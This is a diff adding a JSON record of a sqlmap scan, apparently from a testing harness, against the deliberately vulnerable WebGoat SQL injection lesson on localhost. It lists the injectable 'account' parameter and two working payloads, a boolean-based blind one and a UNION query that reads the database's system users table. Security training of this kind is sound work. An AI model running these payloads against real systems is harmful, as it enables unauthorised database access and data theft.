@@ -1,0 +1,18 @@
+{
+  "tool": "sqlmap_endpoint",
+  "url": "http://localhost:8080/WebGoat/SqlInjection/assignment5a",
+  "param": "account",
+  "method": "POST",
+  "http_status": 200,
+  "status": "completed",
+  "vulnerable": true,
+  "level": 1,
+  "risk": 1,
+  "verdict_line": "sqlmap identified the following injection point(s) with a total of 11377 HTTP(s) requests:",
+  "payloads": [
+    "Type: boolean-based blind",
+    "Payload: account=Smith' AND 5091=5091 AND 'fNhO'='fNhO&operator=&injection=",
+    "Type: UNION query",
+    "Payload: account=Smith' UNION ALL SELECT NULL,NULL,CHAR(113)||CHAR(106)||CHAR(122)||CHAR(107)||CHAR(113)||CHAR(111)||CHAR(88)||CHAR(98)||CHAR(74)||CHAR(117)||CHAR(120)||CHAR(73)||CHAR(88)||CHAR(104)||CHAR(68)||CHAR(119)||CHAR(122)||CHAR(108)||CHAR(104)||CHAR(119)||CHAR(97)||CHAR(102)||CHAR(71)||CHAR(89)||CHAR(109)||CHAR(89)||CHAR(79)||CHAR(79)||CHAR(69)||CHAR(103)||CHAR(80)||CHAR(76)||CHAR(67)||CHAR(104)||CHAR(122)||CHAR(83)||CHAR(90)||CHAR(82)||CHAR(85)||CHAR(108)||CHAR(112)||CHAR(80)||CHAR(122)||CHAR(87)||CHAR(79)||CHAR(113)||CHAR(107)||CHAR(106)||CHAR(122)||CHAR(113),NULL,NULL,NULL,NULL FROM INFORMATION_SCHEMA.SYSTEM_USERS-- TGow&operator=&injection="
+  ]
+}
